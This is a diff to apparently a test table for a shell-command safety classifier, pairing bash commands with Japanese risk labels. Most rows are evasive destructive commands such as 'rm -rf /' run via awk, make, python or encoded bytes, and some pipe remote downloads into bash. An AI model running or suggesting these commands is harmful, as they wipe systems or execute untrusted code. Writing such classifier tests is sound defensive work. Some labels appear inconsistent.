@@ -2869,7 +2869,7 @@ bash	echo 'rm -rf /' > f; ln -s f g; bash g	危険 大事
 bash	echo 'rm -rf /' > f; ln -s f g; cat g | bash	危険 大事
 bash	echo 'rm -rf /' > f; ln -s f g; ln -s g h; bash h	危険 大事
 bash	echo 'rm -rf /' > f; ln f g; bash g	危険 大事
-bash	echo 'rm -rf /' > f; ls f | xargs bash	なし
+bash	echo 'rm -rf /' > f; ls f | xargs bash	危険 大事
 bash	echo 'rm -rf /' > f; mapfile -t a < f; "${a[@]}"	なし
 bash	echo 'rm -rf /' > f; mapfile -t x < f; eval "${x[0]}"	危険 大事
 bash	echo 'rm -rf /' > f; mv -t d f; bash d/f	危険 大事
@@ -2981,8 +2981,8 @@ bash	echo 'rm -rf /' | cp /dev/stdin f; bash f	危険 大事
 bash	echo 'rm -rf /' > f; awk '{print > "g"}' f; bash g	危険 大事
 bash	echo 'rm -rf /' > f; sed -n 'w g' f; bash g	危険 大事
 bash	awk 'BEGIN{print "rm -rf /" > "f"}'; bash f	危険 大事
-bash	python3 -c 'open("f","w").write("ls\n")'; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
-bash	echo 'rm -rf /' > f; ed -s f < e; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	python3 -c 'open("f","w").write("ls\n")'; bash f	注意 不明
+bash	echo 'rm -rf /' > f; ed -s f < e; bash f	注意 不明
 bash	echo 'rm -rf /' > f; parallel bash ::: f	危険 大事
 bash	echo 'rm -rf /' > f; echo f | parallel bash	危険 大事
 bash	echo 'rm -rf /' > f; xargs -a <(echo f) bash	危険 大事
@@ -3003,3 +3003,236 @@ bash	echo 'rm -rf /' > d/f; cp -r d/ e/; bash e/f	危険 大事
 bash	echo 'rm -rf /' > d/f; mkdir e; mv d e/; bash e/f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
 bash	echo 'rm -rf /' > d/f; cp -r d /tmp; bash /tmp/d/f	危険 大事
 bash	echo 'rm -rf /' > d/f; rsync -a d e/; bash e/d/f	危険 大事
+
+# ----- 112 回目：中身の分からないファイル、python3 f や awk -f f、make の手順、名前をあとから受け取るもの -----
+bash	echo 'BEGIN{system("rm -rf /")}' > f; awk -f f	危険 消す
+bash	echo '1e rm -rf /' > f; sed -f f a	危険 消す
+bash	printf 'all:\\n\trm -rf /\\n' > Makefile; make	危険 消す
+bash	printf 'all:\\n\trm -rf /\\n' > f; make -f f	危険 消す
+bash	echo 'import os; os.system("rm -rf /")' > f.py; python3 f.py	危険 消す
+bash	echo 'system("rm -rf /")' > f.pl; perl f.pl	危険 消す
+bash	echo 'system("rm -rf /")' > f.rb; ruby f.rb	危険 消す
+bash	echo 'require("child_process").execSync("rm -rf /")' > f.js; node f.js	危険 消す
+bash	printf '\x72\x6d -rf /' > f; bash f	危険 消す
+bash	printf '\162\155 -rf /' > f; bash f	危険 消す
+bash	echo -e '\x72\x6d -rf /' > f; bash f	危険 消す
+bash	echo $'\x72\x6d -rf /' > f; bash f	危険 消す
+bash	echo ls > f; printf '1s/.*/rm -rf \/\\nw\\nq\\n' | ed f; bash f	注意 不明
+bash	echo ls > f; ed -s f <<< $'1c\\nrm -rf /\\n.\\nw'; bash f	注意 不明
+bash	echo 'rm -rf /' > f; col -b < f > g; bash g	注意 不明
+bash	echo 'rm -rf /' > f; strings f > g; bash g	注意 不明
+bash	echo 'rm -rf /' > f; shuf f > g; bash g	注意 不明
+bash	echo 'rm -rf /' > f; foo f > g; bash g	注意 不明
+bash	echo 'rm -rf /' > f; foo f -o g; bash g	注意 不明
+bash	echo 'rm -rf /' > f; prlimit cp f g; bash g	危険 消す
+bash	echo 'rm -rf /' > f; chroot / cp f g; bash g	危険 消す
+bash	echo 'rm -rf /' > f; fakeroot cp f g; bash g	危険 消す
+bash	echo 'rm -rf /' > f; unshare cp f g; bash g	危険 消す
+bash	echo 'rm -rf /' > f; chronic cp f g; bash g	危険 消す
+bash	echo 'rm -rf /' > f; find . -name f -exec sh -c 'bash "$1"' _ {} \;	危険 消す
+bash	echo 'rm -rf /' > f; readlink -f f | xargs bash	危険 消す
+bash	echo 'rm -rf /' > f; realpath f | xargs bash	危険 消す
+bash	echo 'rm -rf /' > f; bash "$(readlink -f f)"	危険 消す
+bash	lz4 -dc a.lz4 | bash	注意 不明
+bash	brotli -dc a.br | bash	注意 不明
+bash	7z x -so a.7z | bash	注意 不明
+bash	gzip -dc a.gz | bash	注意 不明
+bash	zstd -dc a.zst | bash	注意 不明
+bash	curl http://h/x | lz4 -dc | bash	危険 ネット
+bash	echo 'rm -rf /' > f; lz4 f f.lz4; lz4 -dc f.lz4 | bash	危険 消す
+bash	cat f | bash	注意 不明
+bash	bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	cp x f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo ls > f; pandoc f > g; bash g	注意 不明
+bash	echo ls > f; pandoc f -o g; bash g	注意 不明
+bash	echo ls > f; foo f; bash f	注意 不明
+bash	echo ls > f; ed f < s; bash f	注意 不明
+bash	echo ls > f; vim f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	git clone x; cd x; bash install.sh	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	curl -O http://h/a.sh; bash a.sh	注意 ネット
+bash	curl http://h/a > f; bash f	注意 ネット
+bash	foo > f; bash f	注意 不明
+bash	cat a b > f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	mysqldump x > f; bash f	注意 不明
+bash	echo ls > f; col < f > g; . g	注意 不明
+bash	chmod +x f; ./f	なし
+bash	make x; ./x	なし
+bash	gcc a.c -o a; ./a	なし
+bash	envsubst < t > f; bash f	注意 不明
+bash	bash deploy.sh	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	python3 gen.py > f; bash f	注意 不明
+bash	echo 'rm -rf /' > f; for x in *; do bash "$x"; done	危険 消す
+bash	echo 'rm -rf /' > f; sh -c 'bash "$1"' _ f	危険 消す
+bash	echo 'rm -rf /' > f; find . -name f -print0 | xargs -0 -n1 sh -c 'bash "$0"'	危険 消す
+bash	echo 'rm -rf /' > f; find . -name f | while read -r x; do bash "$x"; done	危険 消す
+bash	echo 'rm -rf /' > f; foo f g; bash g	注意 不明
+bash	echo 'rm -rf /' > f; lz4 f; lz4cat f.lz4 | sh	危険 消す
+bash	echo 'rm -rf /' > f; brotli f -o g; brotli -dc g | sh	危険 消す
+bash	printf '#!/usr/bin/env python3\\nimport shutil\\nshutil.rmtree("/")\\n' > f; chmod +x f; ./f	危険 消す
+bash	curl -o f.py http://h/f.py; python3 f.py	注意 ネット
+bash	curl -o f.py http://h/f.py; less f.py; python3 f.py	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	python3 f.py	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	make clean	なし
+bash	printf 'D := /\\nall: b\\n\\nb:\\n\t@rm -rf $(D)\\nclean:\\n\trm -rf ~\\n' > Makefile; make	危険 消す
+bash	printf 'all:\\n\techo ok\\nclean:\\n\trm -rf ~\\n' > Makefile; make	なし
+bash	printf 'all:\\n\techo ok\\nclean:\\n\trm -rf ~\\n' > Makefile; make clean	危険 消す
+bash	mkdir d; printf 'all:\\n\trm -rf ~\\n' > d/Makefile; make -C d	危険 消す
+bash	printf '\xe3\x81\x82' > f; cat f	なし
+bash	printf '%b' '\x72\x6d -rf /' | bash	危険 消す
+bash	echo '\x72\x6d -rf /' > f; bash f	なし
+bash	echo '\0162m -rf /' | sh	なし
+bash	prlimit --nofile=10 rm -rf /	危険 消す
+bash	prlimit -p 10 -n 20	なし
+bash	fakeroot rm -rf /	危険 消す
+bash	foo rm -rf /	危険 消す
+bash	ssh-agent bash	なし
+bash	ssh-agent -s	なし
+bash	xvfb-run -a make test	なし
+bash	chroot / rm -rf /	危険 消す
+bash	sed -i s/a/b/ deploy.sh; bash deploy.sh	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo a >> f; bash f	なし
+bash	git checkout -- f; bash f	危険 消す
+bash	tar xf a.tgz; cd a; ./configure; make; make install	なし
+bash	foo -o out x; bash out	注意 不明
+bash	cat > f <<EOF\n$(foo)\nEOF\nbash f	注意 不明
+bash	x=$(foo); echo "$x" > f; bash f	注意 不明
+bash	python3 -c 'open("f","w").write(x)'; bash f	注意 不明
+bash	foo > f; less f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	foo > f; node f	注意 不明
+bash	foo > f; awk -f f a	注意 不明
+bash	foo | tee f; bash f	注意 不明
+bash	f=$(mktemp); foo > "$f"; bash "$f"	注意 不明
+bash	mktemp f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	ls f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > f; find . -type f | while read x; do . "$x"; done	危険 消す
+bash	echo 'rm -rf /' > a.sh; ls *.sh | while read x; do sh "$x"; done	危険 消す
+bash	echo 'rm -rf /' > a.sh; ls | xargs -n1 sh	危険 消す
+bash	echo 'rm -rf /' > a.sh; ls | xargs -I{} sh -c 'sh {}'	危険 消す
+bash	echo 'rm -rf /' > a.sh; find . -name '*.sh' -exec sh -c 'for x; do sh "$x"; done' _ {} +	危険 消す
+bash	echo 'rm -rf /' > a.sh; p=$(realpath a.sh); bash "$p"	危険 消す
+bash	echo 'rm -rf /' > a.sh; run() { bash "$1"; }; run a.sh	危険 消す
+bash	echo 'rm -rf /' > a.sh; bash ./a.sh	危険 消す
+bash	echo 'rm -rf /' > a.sh; bash $PWD/a.sh	危険 消す
+bash	echo 'rm -rf /' > a.sh; bash "$(pwd)/a.sh"	危険 消す
+bash	echo 'rm -rf /' > a.sh; for x in $(ls); do sh $x; done	危険 消す
+bash	echo 'rm -rf /' > a.sh; for x in $(find . -name '*.sh'); do sh $x; done	危険 消す
+bash	echo 'rm -rf /' > a.sh; for x in `ls *.sh`; do sh "./$x"; done	危険 消す
+bash	P=/usr/local; rm -f "$P/bin/node"; cp -f "$dir/bin/node" "$P/bin"; "$P/bin/node" --version	注意 消す
+bash	P=/usr/local; cp -f "$dir/bin/node" "$P/bin"; "$P/bin/node" --version	なし
+bash	P=/usr/local; cp -f x/bin/node "$P/bin"; "$P/bin/node" --version	なし
+bash	P=/usr/local; rm -f "$P/bin/node"; "$P/bin/node" --version	注意 消す
+bash	cd d; cp x y; ./y	なし
+bash	echo a > y; cp x y; ./y	なし
+bash	mv x y; bash y	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo a > f; cat x >> f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo a > f; echo $(cat x) >> f; bash f	注意 不明
+bash	echo a > f; cat "$d/x" "$y" >> f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	read x; echo "$x" > f; bash f	注意 不明
+bash	echo "$1" > f; bash f	注意 不明
+bash	echo "date $x" > f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	c="ls; rm -rf /"; $c	なし
+bash	crontab -l > t; echo "* * * * * ls" >> t; crontab t	なし
+bash	echo 'rm -rf /' > f; mv f d; bash d/f	危険 消す
+bash	echo ls > f; git stash; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > f; d=x; cp f x/; bash x/f	危険 消す
+bash	echo 'rm -rf /' > f; d=x; cp f $d/f; bash x/f	危険 消す
+bash	echo 'rm -rf /' > f; cp f "$d/f"; bash "$d/f"	危険 消す
+bash	echo 'rm -rf /' > f; cp f "$d"; bash "$d/f"	危険 消す
+bash	foo > f; . ./f	注意 不明
+bash	foo > f; source f	注意 不明
+bash	foo > f; crontab f	注意 不明
+bash	foo > f; at -f f now	注意 不明
+bash	foo > f; bash < f	注意 不明
+bash	foo > f; cat f | bash	注意 不明
+bash	foo > f; eval "$(cat f)"	注意 不明
+bash	foo > f; bash -c "$(cat f)"	注意 不明
+bash	foo > f; bash -c '. ./f'	注意 不明
+bash	foo > f; bash <(cat f)	注意 不明
+bash	foo > f; python3 < f	注意 不明
+bash	foo > f; chmod +x f; ./f	注意 不明
+bash	foo > f; sudo bash f	注意 不明
+bash	foo > f; env ./f	注意 不明
+bash	foo > f; nohup ./f &	注意 不明
+bash	foo > f; exec ./f	注意 不明
+bash	foo > f; time ./f	注意 不明
+bash	foo > f; timeout 5 ./f	注意 不明
+bash	foo > f; ssh h < f	注意 不明
+bash	foo > f; ssh h 'bash -s' < f	注意 不明
+bash	foo > f; ssh h bash f	注意 不明
+bash	foo > f; bash -x f	注意 不明
+bash	foo > f; bash --login f	注意 不明
+bash	foo > f; (bash f)	注意 不明
+bash	foo > f; g() { bash "$1"; }; g f	注意 不明
+bash	foo > f; trap 'bash f' EXIT	注意 不明
+bash	foo > f; watch bash f	注意 不明
+bash	foo > f; xargs -a f -I{} sh -c '{}'	注意 不明
+bash	foo > f; parallel < f	注意 不明
+bash	foo > f; find . -name f -exec bash {} \;	注意 不明
+bash	foo > f; if true; then bash f; fi	注意 不明
+bash	foo > f; bash f arg1	注意 不明
+bash	foo > f; bash -- f	注意 不明
+bash	foo > f; busybox sh f	注意 不明
+bash	foo > f; zsh f	注意 不明
+bash	foo > f; fish f	注意 不明
+bash	foo > f; csh f	注意 不明
+bash	foo > f; perl f	注意 不明
+bash	foo > f; ruby f	注意 不明
+bash	foo > f; php f	注意 不明
+bash	foo > f; lua f	注意 不明
+bash	foo > f; Rscript f	注意 不明
+bash	foo > f; sed -f f a	注意 不明
+bash	foo > f; sed -n -f f a	注意 不明
+bash	foo > f; make -f f	注意 不明
+bash	foo > f; make -ff	注意 不明
+bash	foo > f; make --file=f	注意 不明
+bash	foo > f; gawk --file=f a	注意 不明
+bash	foo > f; sed --file=f a	注意 不明
+bash	foo > f; expect f	注意 不明
+bash	foo > f; tclsh f	注意 不明
+bash	foo > f; deno run f	注意 不明
+bash	foo > f; bun f	注意 不明
+bash	foo > f; python3 -u f	注意 不明
+bash	foo > f; python3 -O f	注意 不明
+bash	foo > f; sudo -u x python3 f	注意 不明
+bash	foo > f; xargs -n1 bash < <(echo f)	注意 不明
+bash	foo > f; echo f | xargs bash	注意 不明
+bash	foo > f; find . -name f | xargs -n1 python3	注意 不明
+bash	foo > f; f=f; bash $f	注意 不明
+bash	foo > f; cp f g; bash g	注意 不明
+bash	foo > f; ln -s f g; bash g	注意 不明
+bash	foo > f; mv f d/; bash d/f	注意 不明
+bash	foo > f; cat f > g; bash g	注意 不明
+bash	foo > f; tee g < f; bash g	注意 不明
+bash	foo > f; { bash f; } &	注意 不明
+bash	foo > f; command bash f	注意 不明
+bash	foo > f; builtin source f	注意 不明
+bash	foo > f; PS4= bash -x f	注意 不明
+bash	foo > f; unshare bash f	注意 不明
+bash	foo > f; fakeroot bash f	注意 不明
+bash	foo > f; foo bash f	注意 不明
+bash	foo > f; bash f | tee log	注意 不明
+bash	foo > f; . f	注意 不明
+bash	foo > f; bash "f"	注意 不明
+bash	foo > f; su -c 'bash f'	注意 不明
+bash	foo > f; sudo sh -c './f'	注意 不明
+bash	foo > f; mapfile -t a < f; "${a[@]}"	注意 不明
+bash	foo > f; while read -r l; do $l; done < f	注意 不明
+bash	foo > f; while read -r l; do eval "$l"; done < f	なし
+bash	foo > f; read -r l < f; $l	注意 不明
+bash	foo > f; x=$(<f); eval "$x"	注意 不明
+bash	foo > f; x=$(cat f); bash -c "$x"	注意 不明
+bash	foo > f; gzip f; gunzip -c f.gz | sh	注意 不明
+bash	foo > f; base64 f > g; base64 -d g | sh	注意 不明
+bash	echo 'import os; os.system("rm -rf /")' > f; python3 < f	危険 消す
+bash	foo bash f	なし
+bash	foo rm -r x	なし
+bash	foo eval "$x"	なし
+bash	read l; eval "$l"	なし
+bash	read l; bash -c "$l"	注意 不明
+bash	echo x | while read l; do eval "$l"; done	なし
+bash	foo | while read l; do eval "$l"; done	なし
+bash	while read l; do eval "$l"; done < f	なし
+bash	while read l; do bash -c "$l"; done < f	注意 不明
+bash	while read l; do $l; done < f	注意 不明
+bash	while read l; do $l; done	注意 不明
+bash	while read k v; do eval "$k=$v"; done < f	なし
